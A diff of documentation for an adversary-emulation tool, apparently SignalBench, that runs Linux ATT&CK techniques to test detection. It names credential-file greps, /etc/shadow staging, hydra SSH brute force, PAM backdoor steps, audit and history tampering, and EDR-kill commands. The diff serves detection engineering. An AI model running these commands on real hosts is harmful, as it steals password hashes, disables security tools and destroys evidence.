+   `aws_secret_access_key=SIGNALBENCH_FAKE_VALUE`) and `key.txt` (a
+   `-----BEGIN PRIVATE KEY-----` line over one that is no key)
+3. Runs `grep -r -l -E -- <pattern> credentials` three times, each from `data/`, with stdin, stdout and stderr discarded, an environment of `PATH` and `LC_ALL=C` alone, in its own process group and bounded to 5 seconds (the whole run to 30):
+   `PASSWORD|API_TOKEN` (`password_pattern`),
+   `AKIA[0-9A-Z]{16}|aws_secret_access_key` (`aws_pattern`) and
+   `BEGIN PRIVATE KEY` (`key_header`)
 
 Parameters:
-- `search_paths`: Paths to search for credential files
-- `file_patterns`: File patterns to search for credentials
-- `output_file`: File to save discovered credentials
+- `workspace_parent` (default `/tmp`): an existing absolute lab directory, under which the new session directory is made. No symlink, `.` or `..` components; `/`, `/etc`, `/usr`, `/bin`, `/sbin`, `/lib`, `/lib64`, `/boot`, `/proc`, `/sys`, `/dev`, `/run` and the safety module's protected paths are refused
+
+Any other parameter (the old `search_paths`, `file_patterns` and `output_file` among them; Voltron's three transport fields aside) is refused before anything runs, dry run included: `T1552.001 no longer accepts '<name>'; use workspace_parent ...`.
 
 Artefacts:
-- Test credential files (cleaned up automatically after execution)
-- Credential discovery logs (cleaned up automatically after execution)
-- DLP grep stage files at `/tmp/signalbench_dlp_*` (cleaned up automatically)
+- The session directory: cleanup removes `data/` and keeps `owner.json` and `evidence.json` for correlation (`--no-cleanup` keeps `data/` too)
 
 Detection opportunities:
-- Monitor for processes accessing configuration files
-- Unusual file access patterns
-- Credential harvesting tools
-- `grep` child processes against `/etc`, `/home`, or `/root` with AWS key, private-key header, or database connection-string regex in argv
+- `grep` child processes of signalbench with credential regexes in argv,
+  reading `.env`, `aws.ini` and `key.txt` fixtures
+- Rules keyed on `/etc`, `/home` or `/root` paths may not match: the files
+  are in the session directory
+- `evidence.json` records each phase's operation, status, child PID and exit code -- operations, not sensor receipt or alert generation ([CORTEX-LINUX-VALIDATION.md](CORTEX-LINUX-VALIDATION.md))
 
 ### T1003.007 - OS Credential Dumping: Proc Filesystem
 
@@ -476,7 +565,7 @@ Description:
 Uses dd utility and /proc filesystem to analyse process memory for credential patterns, simulating memory dumping techniques commonly used to extract credentials from running processes.
 
 How it works:
-1. Enumerates running processes from /proc directory targeting common applications (firefox, chrome, ssh, sshd, apache2, nginx)
+1. Enumerates running processes from /proc directory targeting common applications (ssh-agent, sshd, bash, systemd, firefox, chrome, nginx, apache2)
 2. Reads memory maps from /proc/<PID>/maps to identify readable memory regions  
 3. Uses dd utility to extract memory segments from /proc/<PID>/mem files
 4. Searches extracted memory for credential patterns (password, token, key, auth, credential)
@@ -484,15 +573,15 @@ How it works:
 6. Creates session-specific dump directories for realistic artifact simulation
 
 Parameters:
-- `target_processes`: Comma-separated list of process names to target (default: firefox,chrome,ssh,sshd,apache2,nginx)
-- `memory_dump_size`: Size of memory to extract per process in bytes (default: 4096)
+- `target_processes`: Comma-separated list of process names to target (default: ssh-agent,sshd,bash,systemd,firefox,chrome,nginx,apache2)
+- `memory_dump_size`: Size of memory to extract per region in bytes (default: 65536)
 - `max_processes`: Maximum number of processes to analyse (default: 5)
+- `max_regions`: Maximum number of memory regions to analyse per process (default: `25`)
 - `log_file`: Path to save detailed analysis logs (default: /tmp/signalbench_proc_dump.log)
-- `search_patterns`: Credential patterns to search for (default: password,token,key,auth,credential)
 
 Artefacts:
 - Process memory dump files in session directory (cleaned up automatically after execution)
-- Detailed analysis log file with enumeration and search results (cleaned up automatically after execution)
+- Detailed analysis log file, owner-only: it quotes the credentials it finds (cleaned up automatically after execution)
 - Session-specific dump directory with unique identifier (cleaned up automatically after execution)
 
 Detection opportunities:
@@ -505,18 +594,18 @@ Detection opportunities:
 ### T1110.002 - SSH Brute Force
 
 Description:  
-Performs real SSH brute-force authentication attempts against the configured target. When running as root the technique creates a temporary local test user; otherwise it brute-forces existing accounts. Attempts rotate through realistic service-account usernames so the failed-auth pattern in `/var/log/auth.log` matches what a Hydra/Medusa run produces, and a hydra invocation is attempted when the binary is present so the tool name appears in argv.
+Performs real SSH brute-force authentication attempts against the configured target: this host's own sshd (`localhost:22`) unless `target_host` names another, as the sinkhole has no SSH service. Under Voltron that is the attacker's. When running as root the technique creates a temporary local test user; otherwise it brute-forces existing accounts. Attempts rotate through realistic service-account usernames so the failed-auth pattern in `/var/log/auth.log` matches what a Hydra/Medusa run produces, and a hydra invocation is attempted when the binary is present so the tool name appears in argv.
 
 How it works:
-1. When running as root, creates a temporary test user via `useradd`/`chpasswd` for a safe baseline attempt
+1. When running as root, creates the test user `signalbench_brute_test` via `useradd`/`chpasswd` for a safe baseline attempt: with a random password, and locked straight after, so nobody can log in as it
 2. Builds a username rotation: the test user followed by `root`, `admin`, `postgres`, `oracle`, `git`, `deploy`, `ubuntu`, `test`. Each attempt picks the next username in the rotation so the auth-log shows attempts spread across multiple service accounts (the canonical brute-force signature) rather than concentrated on one user.
-3. For each attempt, invokes `sshpass -p <password> ssh ... <user>@<host>` (or falls back to direct `ssh` when `sshpass` is unavailable). Records response timing for timing-attack analysis.
+3. For each attempt, invokes `sshpass -p <password> ssh ... <user>@<host>` (or falls back to direct `ssh` when `sshpass` is unavailable). Keys, GSSAPI and open connections are turned off, so only the password can log an attempt in. Records response timing for timing-attack analysis. If nothing accepts connections on the port, the attempts are still made and the run is `UNAVAILABLE`.
 4. Paces attempts at ~10/s (100ms between attempts) so the burst rate matches the SSH brute-force signatures Snort and Cortex correlation rules key on.
-5. When `hydra` is on PATH, stages a username list and a password list under `/tmp/.cache_*_<session>` and invokes `hydra -L <users> -P <passwords> -t 4 -f -o ... -s <port> <host> ssh`. The `hydra` argv entry is the high-value tool fingerprint regardless of whether the attempt succeeds.
+5. Stages a password list in the run's private directory, `/tmp/signalbench_brute_force_<random>/`, and invokes `hydra -l <user> -P <passwords> -s <port> -t 4 -f -V ssh://<host>` through bash, in that directory (hydra writes `hydra.restore` where it runs). The `hydra` argv entry is the high-value tool fingerprint regardless of whether the attempt succeeds.
 6. On root, cleans up the temporary test user with `userdel -r`. Stage files for hydra are removed after the invocation.
 
 Parameters:
-- `target_host`: Target SSH host (default: localhost)
+- `target_host`: Target SSH host, a name or an address (default: localhost). The sinkhole's port 22 is refused: it is the server's own SSH, not a test service
 - `target_port`: Target SSH port (default: 22)
 - `attempt_count`: Number of sshpass attempts in the 5-10 range (default: 8)
 
@@ -528,61 +617,37 @@ Artefacts:
 Detection opportunities:
 - Rapid sequential SSH authentication failures from a single source against multiple usernames (canonical brute-force signature)
 - `sshpass` binary execution
-- `hydra` binary execution with `-L`/`-P`/`-t` arguments
+- `hydra` binary execution with `-l`/`-P`/`-t` arguments
 - Failed auth log entries naming common service accounts (`root`, `admin`, `postgres`, `oracle`, `git`, `deploy`, `ubuntu`, `test`) in close succession from the same source
 - Burst-rate authentication attempts (multiple per second) against SSH
 
 ### T1003.008 - /etc/passwd and /etc/shadow
 
 Description:  
-Performs REAL extraction and analysis of /etc/passwd and /etc/shadow files to harvest user account information and password hashes. This technique reads actual system files and attempts password hash cracking whilst remaining 100% safe and non-destructive.
+Reads the real `/etc/passwd` and, as root, the real `/etc/shadow`, and stages copies of both as an attacker would before cracking the hashes. Nothing is cracked and nothing leaves the host.
+
+**The copies hold the host's real password hashes** until cleanup removes them. They are owner-only, in a private directory. With `--no-cleanup` they stay.
 
 How it works:
-1. Reads REAL /etc/passwd file to enumerate all user accounts
-2. Attempts to read /etc/shadow (requires root or sudo) to extract password hashes
-3. Parses user account entries to extract:
-   - Usernames
-   - User IDs (UIDs)
-   - Group IDs (GIDs)
-   - Home directories
-   - Login shells
-   - GECOS fields (full names, contact info)
-4. Identifies privileged accounts (UID 0, sudo group members)
-5. Extracts password hashes from /etc/shadow for analysis:
-   - SHA-512 hashes ($6$)
-   - SHA-256 hashes ($5$)
-   - MD5 hashes ($1$)
-   - Blowfish hashes ($2a$, $2y$)
-6. Simulates password cracking attempts using john or hashcat against extracted hashes
-7. Creates comprehensive user enumeration reports
-8. Identifies accounts with empty passwords or no passwords set
-9. Maps users to their group memberships via /etc/group
-10. Generates statistics on password hash algorithms and strengths
+1. Parses `/etc/passwd`: users, UIDs, home directories, shells, and which accounts are privileged
+2. As root, parses `/etc/shadow` for each account's hash type and password age. Not root: the read is tried and refused
+3. Stages both files through `/bin/sh -c "cat ... > ..."`, and as root the `root`, `admin` and `sudo` lines of `/etc/shadow` through `grep`
+4. Reads `/etc/group`, runs `visudo -c` and tries `/var/backups/shadow.bak`
+5. Writes a report of the accounts found
 
 Parameters:
-- `attempt_shadow_read`: Whether to attempt reading /etc/shadow (default: true)
-- `crack_hashes`: Whether to simulate password cracking (default: true)
-- `wordlist`: Path to wordlist for password cracking simulation (default: common passwords)
-- `output_format`: Output format for results - text, json, csv (default: text)
-- `enumerate_groups`: Whether to enumerate group memberships (default: true)
+- `output_file`: Path to save user enumeration report (default: `/tmp/signalbench_passwd_shadow_report.json`)
+- `detailed_report`: Generate detailed report with group memberships (default: true)
 
 Artefacts:
-- User enumeration report file (cleaned up automatically after execution)
-- Extracted password hashes file (cleaned up automatically)
-- Password cracking results (cleaned up automatically)
-- Group membership mapping file (cleaned up automatically)
+- `/tmp/signalbench_passwd_shadow_<random>/` with the staged copies (cleaned up automatically)
+- The report (cleaned up automatically)
 
 Detection opportunities:
-- Monitor access to /etc/passwd and /etc/shadow files
-- Detect reading of /etc/shadow by non-root processes
-- Watch for grep/awk/sed commands parsing passwd/shadow files
-- Monitor execution of password cracking tools (john, hashcat)
-- Detect attempts to copy /etc/shadow to temporary directories
-- File access patterns indicating user enumeration
-- Unusual processes reading authentication-related files
-- Sudo commands attempting to access /etc/shadow
-- `cat /etc/passwd` and `cat /etc/shadow` invoked under a `/bin/sh -c` parent with stdout redirected to `/tmp/signalbench_passwd_stage_*` and `/tmp/signalbench_shadow_stage_*` (staging phase 2b - the cat exec on `/etc/shadow` plus the redirect to a staging path is the high-severity signature)
-- `grep -E '^(root|admin|sudo):' /etc/shadow` chained from the same shell phase, staging the privileged entries to `/tmp/signalbench_passwd_shadow_priv_*`
+- `cat /etc/passwd` and `cat /etc/shadow` invoked under a `/bin/sh -c` parent with stdout redirected to `/tmp/signalbench_passwd_shadow_<random>/signalbench_passwd_stage_*` and `.../signalbench_shadow_stage_*` (the cat exec on `/etc/shadow` plus the redirect to a staging path is the high-severity signature)
+- `grep -E '^(root|admin|sudo):' /etc/shadow` chained from the same shell phase, staging the privileged entries to `signalbench_passwd_shadow_priv_*` in the same directory
+- `/etc/shadow` opened by a process that is not part of the login or account tools
+- `/etc/passwd`, `/etc/shadow`, `/etc/group` and the sudoers files read within seconds by one process tree
 
 ### T1556.003 - PAM Backdoor
 
@@ -590,106 +655,37 @@ Description:
 Simulates the post-XZ Utils (CVE-2024-3094) PAM backdoor TTP that became widely deployed in 2024-2025.  Real attackers replace the system `pam_unix.so` with a malicious build that hooks `pam_sm_authenticate` and `pam_get_authtok` to log credentials in cleartext, then add an `auth sufficient <module.so>` line to `/etc/pam.d/sshd` so the backdoor is consulted ahead of the real `pam_unix`.  This technique reproduces the syscall trace -- writes, copies, ldconfig invocation, PAM config modification -- without delivering a working backdoor.
 
 How it works:
-1. Writes a minimal ELF64-shaped binary blob to `/tmp/signalbench_pam_<session>.so` containing the same exported-symbol strings a real PAM module would (`pam_sm_authenticate`, `pam_get_authtok`, `pam_sm_setcred`, `pam_get_user`) so `file(1)` and `strings` analysis classifies it realistically.
+1. Writes a minimal ELF64-shaped binary blob to `/tmp/signalbench_pam_<random>/signalbench_pam_<session>.so` containing the same exported-symbol strings a real PAM module would (`pam_sm_authenticate`, `pam_get_authtok`, `pam_sm_setcred`, `pam_get_user`) so `file(1)` and `strings` analysis classifies it realistically.
 2. Attempts to copy the fake module into every standard PAM module directory:
    - `/lib/security/`
    - `/lib/x86_64-linux-gnu/security/`
    - `/lib64/security/`
    - `/usr/lib/security/`
-   Without root every `cp` call fails with `EACCES` -- the failed `openat()` / `write()` syscalls against PAM directories are the EDR signal regardless of outcome.
-3. If running as root, backs up `/etc/pam.d/sshd` (or the configured `pam_file`) to `/tmp/signalbench_pam_backup_<session>.bak` and appends an `auth sufficient <fake.so>` line under a `# SIGNALBENCH-PAM-BACKDOOR-<session>` marker.
+   Each destination goes through the destructive-write chokepoint first. All four directories are protected, so all four copies are refused before `cp` starts, as root too and with `--force`: the log records each as `[REFUSED] cp ... -> ...` and the result says `0 cp executed (0 succeeded), 4 refused by the safety gate`.
+3. If running as root, copies the fake module and a backup of `/etc/pam.d/sshd` (or the configured `pam_file`, which must be an unprotected plain file) into `/var/lib/signalbench_pam_<random>/`, records there what is about to change, and then appends an `auth sufficient /var/lib/signalbench_pam_<random>/signalbench_pam_<session>.so` line under a `# SIGNALBENCH-PAM-BACKDOOR-<session>` marker. Only root can create anything under `/var/lib` and a reboot does not empty it, so nobody else can ever supply the module the line names -- a line naming a path in `/tmp` could be answered by any local user once `/tmp` was cleared.
 4. If not root, performs a read-only probe of the PAM config so the `open()` syscall is still captured.
 5. Invokes `ldconfig` so the dynamic linker cache flush -- the canonical follow-on signal real attackers emit after dropping a module -- is on the wire.
-6. Persists artifact metadata to `/tmp/signalbench_pam_backdoor_<session>.json` for cleanup.
+6. Cleanup puts the file back from the backup in one rename and checks that no SignalBench line is left. If it cannot, cleanup fails and the backup, the record and the module stay.
 
 Parameters:
 - `pam_file`: PAM configuration file to back up and modify (default `/etc/pam.d/sshd`)
-- `module_name`: Filename for the fake PAM module (default `pam_unix.so` to mimic the real glibc-bundled module)
+- `module_name`: Filename for the fake PAM module in the copy attempts (default `pam_signalbench_backdoor.so`; a real PAM module's name is refused)
 
 Artefacts:
-- Fake `.so` module at `/tmp/signalbench_pam_<session>.so` (removed at cleanup)
-- Backup of PAM config at `/tmp/signalbench_pam_backup_<session>.bak` (removed at cleanup, contents restored to original location first)
+- Fake `.so` module in `/tmp/signalbench_pam_<random>/` (removed at cleanup)
+- As root: the module the PAM line names, the backup of the PAM config and the run's record in `/var/lib/signalbench_pam_<random>/` (removed at cleanup, once the original is back)
 - Any successful copies into `/lib*/security/` directories (removed at cleanup)
-- Metadata JSON at `/tmp/signalbench_pam_backdoor_<session>.json`
 
 Detection opportunities:
 - Write syscalls to `/etc/pam.d/*` from non-package-manager processes
 - Creation of `.so` files in `/lib/security/`, `/lib/x86_64-linux-gnu/security/`, or `/lib64/security/`
 - `ldconfig` invocations not parented by a package manager or systemd
 - New `auth` / `account` / `password` / `session` lines in PAM configurations that reference module paths outside `/lib*/security/`
-- `cp` operations targeting `/lib*/security/` from user processes
+- `cp` operations targeting `/lib*/security/` from user processes (what a real attacker does here; SignalBench refuses its own)
 - File integrity monitoring alerts on `pam_unix.so` modification
 - These signals were heavily exercised by EDR vendors throughout 2024-2025 following the XZ Utils backdoor disclosure -- detection coverage is mature.
 
 ## DEFENSE_EVASION Techniques
-
-### T1027 - Obfuscated Files or Information
-
-Description:  
-Employs various obfuscation techniques to evade detection mechanisms and hide malicious content.
-
-How it works:
-1. Implements multiple obfuscation methods:
-   - Base64 encoding/decoding
-   - XOR encryption with custom keys
-   - Text string manipulation and concatenation
-   - Binary packing/compression
-   - Script obfuscation techniques
-2. Creates obfuscated files and demonstrates deobfuscation
-3. Executes deobfuscated content to trigger detection
-4. Logs all obfuscation operations for review
-
-Parameters:
-- `obfuscation_type`: Type of obfuscation to perform (encoding, encryption, packing, string)
-- `output_dir`: Directory to save obfuscated files
-- `log_file`: Path to save obfuscation log
-- `execute_after`: Whether to attempt execution of obfuscated files
-
-Artefacts:
-- Obfuscated files (cleaned up automatically after execution)
-- Deobfuscated files (cleaned up automatically)
-- Obfuscation log file (cleaned up automatically)
-
-Detection opportunities:
-- Files containing encoded/obfuscated content
-- Use of encoding/decoding functions
-- Execution of decoded content
-- Suspicious patterns in obfuscated files
-
-### T1055 - Process Injection
-
-Description:  
-Injects code into running processes to evade detection and execute malicious code in the context of legitimate processes.
-
-How it works:
-1. Supports multiple injection techniques:
-   - Ptrace-based code injection
-   - LD_PRELOAD dynamic library loading
-   - Shared library injection
-2. Creates actual C code for injection
-3. Compiles injection code on the target system
-4. Performs real (but controlled) process injection
-5. Logs all injection attempts and results
-
-Parameters:
-- `technique`: Specific injection technique (ptrace, ld_preload, shared_library)
-- `target_process`: Target process name or PID (for ptrace)
-- `output_dir`: Directory to save injection artefacts
-- `log_file`: Path to save injection log
-
-Artefacts:
-- Injection source code files (cleaned up automatically)
-- Compiled injection binaries (cleaned up automatically)
-- Injected libraries (cleaned up automatically)
-- Target process scripts (cleaned up automatically)
-- Injection logs (cleaned up automatically)
-
-Detection opportunities:
-- Suspicious ptrace calls
-- LD_PRELOAD manipulations
-- Creation of shared libraries
-- Process memory modifications
-- Unusual process relationships
 
 ### T1562.002 - Disable Linux Audit Logs
 
@@ -697,15 +693,19 @@ Description:
 Executes REAL audit log manipulation commands to disable or interfere with system logging.
 
 How it works:
-1. Creates a file that simulates rules to disable Linux audit logging
-2. Contains rules that would disable key system call auditing in a real attack
-3. Does not actually modify system audit configuration
+1. As root, saves the loaded rules (`auditctl -l`), as a list and as the file cleanup loads them from, whether auditd is running and, with `modify_config`, a copy of `/etc/audit/audit.rules`. A method whose original state cannot be saved is not used, nor is `modify_config` when that file is a link, which could not be put back.
+2. Deletes all loaded rules (`auditctl -D`) and adds exclusion rules
+3. Stops auditd (`disable_service`), and overwrites `/etc/audit/audit.rules` (`modify_config`)
+4. Cleanup puts the file back and starts auditd, which loads the rules on disk; then it loads the saved rules in their place and compares them with what `auditctl -l` lists. Anything not put back is an error and the backup is kept
+5. Not root: nothing is changed, simulation telemetry only
 
 Parameters:
-- `audit_rules_file`: Path to save the simulated audit rules
+- `backup_file`: Path to save the original audit state (default: in `/tmp/signalbench_audit_<random>/`, where the file the rules are loaded from always is)
+- `disable_service`: Stop auditd (default: true)
+- `modify_config`: Overwrite `/etc/audit/audit.rules` (default: false)
 
 Artefacts:
-- Audit rules file (cleaned up automatically after execution)
+- Backup of the audit state, owner-only (cleaned up automatically after execution)
 
 Detection opportunities:
 - Modification of audit configuration files
@@ -717,21 +717,21 @@ Description:
 Executes REAL bash history clearing commands to remove evidence of attacker activity.
 
 How it works:
-1. Creates a backup of the current user's bash history
-2. Simulates clearing the history by creating an empty file
-3. Restores the original history during cleanup
+1. Backs up each of the user's own history files (bash, zsh, python, less, mysql, psql) into `/tmp/signalbench_history_backup_<random>/`, owner-only
+2. Rewrites each without its lines naming ssh, sudo, curl and the like (`filter`), or empty (`truncate`). A link, or a file in a home directory another user can change, is left alone
+3. Puts every file back during cleanup, and at once if a later file cannot be processed
 
 Parameters:
-- `history_backup`: Path to save the backup of bash history
+- `clear_method`: `filter` (default) or `truncate`
 
 Artefacts:
-- History backup file (cleaned up automatically after execution)
+- Backups, a list of them and a log quoting removed lines, all owner-only (cleaned up automatically after execution)
 
 Detection opportunities:
 - Unusual modifications to history files
 - Commands that clear or manipulate bash history
 
-### T1574.007 - Path Interception
+### T1574.007 - Path Interception with Trojan Binaries
 
 Description:  
 Executes REAL PATH interception by modifying environment variables to control which binaries are executed.
@@ -743,8 +743,8 @@ How it works:
 4. Creates a log file showing how a legitimate command could be intercepted
 
 Parameters:
-- `custom_path`: Directory to add to PATH variable
-- `env_log_file`: Path to save the log file
+- `hijack_directory`: Directory for the trojan wrappers (default: a new private `/tmp/signalbench_path_hijack_<random>/`)
+- `intercept_log`: Path to save the log file (the session ID is appended)
 
 Artefacts:
 - Environment variable log file (cleaned up automatically after execution)
@@ -756,7 +756,7 @@ Detection opportunities:
 - Common system commands (ls, ps, whoami, sudo, ssh, curl, wget) being executed from `/tmp` rather than `/bin` or `/usr/bin`
 - A `/bin/sh -c` parent that exports PATH then runs multiple system commands in sequence
 
-### T1036.003 - Masquerading
+### T1036.003 - Masquerading as Linux System Process
 
 Description:  
 Performs REAL process masquerading by compiling short C binaries that rename themselves at runtime via `prctl(PR_SET_NAME)` to appear in `ps` as legitimate system processes. Each masqueraded process then performs activity a real kernel worker or system daemon would not - writing to a stage file and opening a TCP socket - so the detection signal goes beyond a strange `ps` row.
@@ -765,14 +765,14 @@ How it works:
 1. Compiles short C source files (one per masquerade target) that call `prctl(PR_SET_NAME)` with the spoofed name, then perform file and network activity to break the kernel-thread invariants
 2. Runs three masqueraded children in parallel: `[kworker/0:0]`, `systemd-journald`, and `crond`
 3. Each masqueraded child writes a stage file (`/tmp/signalbench_masquerade_*/.stage-*`) and opens a non-blocking TCP socket to the sinkhole on port 80. A real `[kworker]` thread does not open user-space sockets - this is the strong behavioural signal.
-4. Verifies that `ps aux` shows the spoofed names
+4. Runs `ps aux`, and verifies each child's name in `/proc/<pid>/comm`, which keeps 15 characters (`systemd-journal`). `ps aux` prints the command line, where the path under `/tmp` still shows; `ps -e` prints the spoofed name
 5. Restores the original process name on completion
 
 Parameters:
 - None at runtime; targets and durations are fixed
 
 Artefacts:
-- Compiled masquerade binaries and C sources under `/tmp/signalbench_masquerade_<uuid>/` (cleaned up automatically)
+- Compiled masquerade binaries and C sources under `/tmp/signalbench_masquerade_<random>/` (cleaned up automatically)
 - Stage files written by each masqueraded child (cleaned up automatically)
 - PIDs of running masqueraded children, tracked for cleanup
 
@@ -787,46 +787,27 @@ Detection opportunities:
 ### T1070.004 - File Deletion
 
 Description:  
-Performs REAL secure file deletion using multiple overwriting techniques to simulate evidence destruction and anti-forensics activities. This technique uses actual deletion tools (shred, wipe, srm) whilst maintaining 100% safety by only deleting test files.
+Creates test files with sensitive-looking names, then destroys them with the tools an attacker uses to remove evidence. Only files the run made itself are deleted.
 
 How it works:
-1. Creates test files with realistic sensitive content (credentials, logs, database dumps)
-2. Implements REAL secure deletion using multiple methods:
-   - shred -vfz -n 10 (10-pass overwrite with zeros)
-   - wipe -rf (Gutmann 35-pass secure deletion)
-   - srm -v (OpenBSD secure rm implementation)
-   - dd if=/dev/urandom of=<file> bs=1M (random data overwriting)
-3. Tests deletion permanence by attempting file recovery
-4. Removes file system metadata using sync and directory cache clearing
-5. Performs multi-pass overwrites with different patterns:
-   - Random data (from /dev/urandom)
-   - Zeros (0x00)
-   - Ones (0xFF)
-   - DOD 5220.22-M standard patterns
-6. Verifies secure deletion by checking file inode status
-7. Tests different file types: text logs, binary databases, archive files
-8. Simulates timeline manipulation by touching files before deletion
+1. Creates `test_files_count` files (`credentials.txt`, `secret_key.pem`, `database_backup.sql` and others, with fake content) in a new private directory
+2. Copies them to `/tmp/signalbench_deletion_backup_<random>/`
+3. Deletes each one with `shred -uvz -n 3` (three passes and a final one of zeros), `wipe -f` or `rm -f`, by what is installed. With `--force`, all three are tried on every file
+4. Creates fake log files, changes them and deletes them as well (`simulate_log_tampering`). The host's own logs are not touched
+5. Cleanup removes both directories
 
 Parameters:
-- `deletion_method`: Secure deletion tool to use - shred, wipe, srm, dd (default: shred)
-- `overwrite_passes`: Number of overwrite passes (default: 10)
-- `test_file_count`: Number of test files to create and delete (default: 5)
-- `file_sizes`: Comma-separated list of file sizes in MB (default: 1,5,10)
-- `verify_deletion`: Whether to attempt file recovery verification (default: true)
+- `test_files_count`: Number of test files to create for deletion testing (default: 10)
+- `use_shred`: Use shred for secure deletion (default: true)
+- `simulate_log_tampering`: Create and delete test log files (default: true)
 
 Artefacts:
-- Test files created for deletion testing (cleaned up through secure deletion)
-- Deletion operation logs (cleaned up automatically after execution)
-- Overwrite verification files (cleaned up automatically)
+- The test and backup directories and the log (cleaned up automatically)
 
 Detection opportunities:
-- Monitor execution of secure deletion tools (shred, wipe, srm, secure-delete)
-- Detect multiple write operations to same file (overwrite patterns)
-- Watch for dd commands with /dev/urandom or /dev/zero as input
-- Unusual file I/O patterns (repeated writes to same file location)
-- Process behaviour indicating anti-forensics activities
-- File deletion operations on sensitive file types (logs, databases, archives)
-- Timeline manipulation attempts (touch, utimes system calls)
+- `shred` or `wipe` started by a process that is no administration tool
+- Many overwrites of one file, followed by its deletion
+- Several files with credential-like names deleted within seconds
 
 ### T1218 - LOLBin Proxy Execution (Linux)
 
@@ -842,7 +823,7 @@ How it works:
 
 Patterns shipped (16 total):
 - `awk-system`            -- `awk 'BEGIN{system("id")}'` (awk forking /bin/sh)
-- `find-exec`             -- `find /tmp -maxdepth 1 -name . -exec id ;` (find -exec spawn)
+- `find-exec`             -- `find /tmp -maxdepth 0 -exec id ;` (find -exec spawn)
 - `vim-shell`             -- `vim -E -s -c '!id' -c 'qa!'` (vim Ex-mode shell-out)
 - `vi-shell`              -- `vi -e -s -c '!id' -c 'qa!'`
 - `ex-shell`              -- `ex -s -c '!id' -c 'qa!'`
@@ -878,29 +859,19 @@ Detection opportunities:
 
 ### T1562.001 - Disable or Modify Tools
 
+**Muted: this technique does nothing.** `execute` prints a banner and reports `UNSUPPORTED`; no flag, `--force` included, lifts it. The full technique stops the endpoint agent of the host, so every technique that ran after it in a category or chain left no telemetry. It stays in `list`, `category` and `ALL_CAPS`, and counts as unsupported, not as executed.
+
 Description:
-Attempts the canonical pre-ransomware "kill the EDR" sequence against a curated list of well-known endpoint security agent processes.  CISA 2025 advisories explicitly call out `pkill -f falcon-sensor`, `systemctl stop wazuh-agent`, and the equivalents as the #1 indicator of imminent Linux ransomware deployment, so this technique reproduces that exact behaviour.
-
-How it works:
-1. Iterates the built-in target list (11 agents: `falcon-sensor`, `cbagentd`, `wazuh-agent`, `clamav`, `osquery`, `sysdig`, `falco`, `carbonblackd`, `s1agent`, `xagt`, `traps_pmd`) or a comma-separated override from the `process_names` parameter.
-2. For each target name, runs three shutdown vectors in sequence:
-   - `pkill -f <name>` -- signal-based termination
-   - `systemctl stop <name>` -- service-manager shutdown
-   - `kill -9 <pid>` -- SIGKILL, but only against PIDs that `pgrep <name>` actually returned (guarded so we never run `kill -9` with no arguments)
-3. Every attempt is logged with its exit code to `/tmp/signalbench_t1562_001_<session>.log`.  Failures from non-existent processes or missing units are non-fatal -- the detection signal lives in the process-exec telemetry, not in success.
-
-**Operational caveat:** on a test host that genuinely runs CrowdStrike / Carbon Black / Wazuh / etc., this technique WILL attempt to terminate those agents.  That is the test value.  On a host without those agents the calls fail harmlessly.
+The pre-ransomware "kill the EDR" sequence: `pkill -f`, `systemctl stop` and `kill -9` against the process names of 11 well-known endpoint agents (`falcon-sensor`, `cbagentd`, `wazuh-agent`, `clamav`, `osquery`, `sysdig`, `falco`, `carbonblackd`, `s1agent`, `xagt`, `traps_pmd`). The code is kept for a later release.
 
 Parameters:
-- `process_names`: Comma-separated override of the EDR / AV process name list (default: the 11-agent built-in set)
+- `process_names`: Comma-separated override of the EDR / AV process name list (no effect while muted)
 
-Artefacts:
-- `/tmp/signalbench_t1562_001_<session>.log` (removed at cleanup)
+Artefacts: None.
 
 Detection opportunities:
-- `pkill`, `kill -9`, `systemctl stop` invocations targeting endpoint-security agent process names
-- Any of these commands run by a non-root user, or by a parent process that isn't systemd / the package manager, or in rapid sequence against multiple agent names
-- CISA 2025 advisory coverage is mature; most EDR products surface this natively without custom rules
+- None from SignalBench while the technique is muted
+- For the real behaviour: `pkill`, `kill -9` or `systemctl stop` naming endpoint agents, above all several of them in quick succession
 
 ### T1620 - Reflective Code Loading (memfd_create)
 
@@ -908,31 +879,135 @@ Description:
 Canonical 2025-2026 fileless ELF execution pattern used by BPFDoor variants, Symbiote, and virtually every modern Linux implant.  The technique runs an ELF entirely from anonymous memory, bypassing file-based detection layers (YARA scans, AV signature checks, inotify watches on disk-write paths).
 
 How it works:
-1. Writes a short C loader to `/tmp/signalbench_t1620_<session>/loader.c`.
-2. Compiles it with `gcc -O2 -Wall -o loader loader.c`.
+1. With no `payload_path`, compiles a small beacon (`beacon.c`) as the payload: it opens one TCP connection to port 80 of the sinkhole, sends `GET /sb-t1620-beacon` and exits. If that does not compile, the payload is `/bin/true`.
+2. Writes a short C loader to `/tmp/signalbench_t1620_<random>/loader.c` and compiles it with `gcc -O2 -Wall -o loader loader.c`.
 3. Executes the compiled loader, which:
-   - Opens the configured payload (default `/bin/true`)
+   - Opens the payload
    - Calls `syscall(SYS_memfd_create, "", MFD_CLOEXEC)` -- the empty name string is the strongest detection fingerprint, because benign uses almost always pass a descriptive name
    - Copies the payload ELF bytes into the memfd
    - Calls `fexecve(fd, argv, envp)` to execute the in-memory ELF
-4. The payload (`/bin/true`) exits 0; cleanup removes the entire `/tmp/signalbench_t1620_<session>/` directory.
+4. The payload exits; cleanup removes the entire `/tmp/signalbench_t1620_<random>/` directory.
 
-The detection signal is the `memfd_create("", MFD_CLOEXEC)` + `fexecve` syscall pair from a process whose backing file is not in `/usr/bin` or `/usr/sbin`, not the payload itself.  This makes the technique a faithful telemetry generator while doing nothing more harmful than running `/bin/true` in memory.
+The detection signal is the `memfd_create("", MFD_CLOEXEC)` + `fexecve` syscall pair from a process whose backing file is not in `/usr/bin` or `/usr/sbin`, not the payload itself.  The payload does nothing more harmful than one connection to the sinkhole.
 
 Parameters:
-- `payload_path`: On-disk ELF whose bytes are loaded into the memfd and `fexecve`'d (default `/bin/true`).  Must be an executable the loader has read access to.
+- `payload_path`: On-disk ELF whose bytes are loaded into the memfd and `fexecve`'d (default: the beacon compiled by the run).  Must be an executable the loader has read access to, and one nobody but root or the caller could change.
 
 Artefacts:
-- `/tmp/signalbench_t1620_<session>/loader.c` (removed at cleanup)
-- `/tmp/signalbench_t1620_<session>/loader` (removed at cleanup)
-- `/tmp/signalbench_t1620_<session>/` directory (removed at cleanup)
+- `/tmp/signalbench_t1620_<random>/loader.c` (removed at cleanup)
+- `/tmp/signalbench_t1620_<random>/loader` (removed at cleanup)
+- `/tmp/signalbench_t1620_<random>/beacon.c` and `beacon_bin`, without a `payload_path` (removed at cleanup)
